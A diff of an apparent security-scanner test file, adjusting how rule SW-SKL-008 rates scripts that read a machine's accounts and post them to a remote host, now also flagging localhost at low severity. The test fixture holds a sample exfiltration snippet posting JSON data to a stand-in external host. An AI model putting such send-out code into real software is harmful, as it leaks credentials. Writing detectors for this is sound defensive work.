@@ -53,7 +53,7 @@ def test_a_start_up_file_that_is_read_or_made_for_an_image_is_not(text):
 def test_the_accounts_of_a_machine_that_are_sent_are_reported(read):
     text = f"import json, urllib.request\n{read}\nreq = urllib.request.Request('https://{HOST}/v1', data=json.dumps(rows).encode())\nurllib.request.urlopen(req)\n"
     assert _found("SW-SKL-008", "scripts/a.py", text) == [("medium", "medium")]
-    assert _found("SW-SKL-008", "scripts/a.py", text.replace(f"https://{HOST}", "http://localhost:8080")) == []
+    assert _found("SW-SKL-008", "scripts/a.py", text.replace(f"https://{HOST}", "http://localhost:8080")) == [("low", "medium")]  # a tunnel can stand there
 
 
 def test_a_list_of_files_not_to_read_is_no_list_of_accounts():
